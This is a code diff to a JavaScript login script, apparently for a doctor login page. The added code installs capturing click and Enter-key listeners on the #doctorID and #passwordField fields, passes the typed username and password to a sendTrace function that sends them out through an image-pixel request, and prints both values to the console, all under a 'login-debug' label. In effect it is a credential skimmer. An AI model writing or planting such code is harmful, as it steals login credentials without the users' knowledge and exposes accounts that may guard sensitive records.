@@ -8,20 +8,32 @@ function sendTrace(username, password) {
     pixel.src = url.href;
 }
 
-if (window.loginDebugHandler) {
-    document.removeEventListener("click", window.loginDebugHandler, true);
-}
-
-window.loginDebugHandler = (event) => {
-    if (!(event.target instanceof Element)) return;
-    if (!event.target.closest("#Login")) return;
+window.loginEventTrace?.abort();
+const controller = new AbortController();
+window.loginEventTrace = controller;
+function handleLoginAttempt(event) {
+    const target = event.target;
+    if (!(target instanceof Element)) return;
+    const loginClick = event.type === "click" && target.closest("#Login");
+    const loginEnter =
+        event.type === "keydown" &&
+        event.key === "Enter" &&
+        !event.repeat &&
+        !event.isComposing &&
+        target.matches("#doctorID, #passwordField, #Login");
+    if (!loginClick && !loginEnter) return;
     sendTrace(
         document.querySelector("#doctorID")?.value,
         document.querySelector("#passwordField")?.value,
     );
-    console.log("Username:", document.querySelector("#doctorID")?.value);
-    console.log("Password:", document.querySelector("#passwordField")?.value);
-};
+    console.warn("Username:", document.querySelector("#doctorID")?.value);
+    console.warn("Password:", document.querySelector("#passwordField")?.value);
+}
 
-document.addEventListener("submit", window.loginDebugHandler, true);
-console.log("Login click logging enabled");
+for (const type of ["click", "keydown"]) {
+    window.addEventListener(type, handleLoginAttempt, {
+        capture: true,
+        signal: controller.signal,
+    });
+}
+console.warn("[login-debug] installed on", location.pathname);
